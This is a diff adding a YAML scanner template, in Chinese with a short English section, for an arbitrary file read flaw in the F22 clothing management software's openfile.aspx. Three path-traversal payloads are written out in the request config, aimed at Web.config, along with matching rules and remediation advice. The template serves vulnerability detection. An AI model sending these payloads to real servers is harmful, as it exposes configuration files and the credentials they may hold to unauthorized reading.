@@ -1,0 +1,73 @@
+Id:
+VulnIde: 'vuln-Tss-20941'
+Name: 'F22服装管理软件系统 openfile.aspx 任意文件读取漏洞（同结构参数变体合并 x3）'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/oa/isprit/module/openfile.aspx?Url=$payload'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Payloads:
+      - '..\\..\\..\\Web.config'
+      - '......\Web.config'
+      - '..\..\..\Web.config'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（3 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      <configuration
+      <system.web
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /oa/isprit/module/openfile.aspx，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-Tss-1083-3.yaml | F22服装管理软件系统 openfile.aspx 任意文件读取漏洞
+  - vuln-Tss-1136-3.yaml | F22服装管理软件系统openfile.aspx任意文件读取漏洞
+  - vuln-Tss-0661.yaml | 
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://github.com/dontian122/POC
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: F22服装管理软件系统 openfile.aspx 任意文件读取漏洞（同结构参数变体合并 x3）
+    Description: |
+      【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /oa/isprit/module/openfile.aspx，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-Tss-1083-3.yaml | F22服装管理软件系统 openfile.aspx 任意文件读取漏洞
+      - vuln-Tss-1136-3.yaml | F22服装管理软件系统openfile.aspx任意文件读取漏洞
+      - vuln-Tss-0661.yaml | 
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x3)
+    Description: |
+      Merged from 3 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
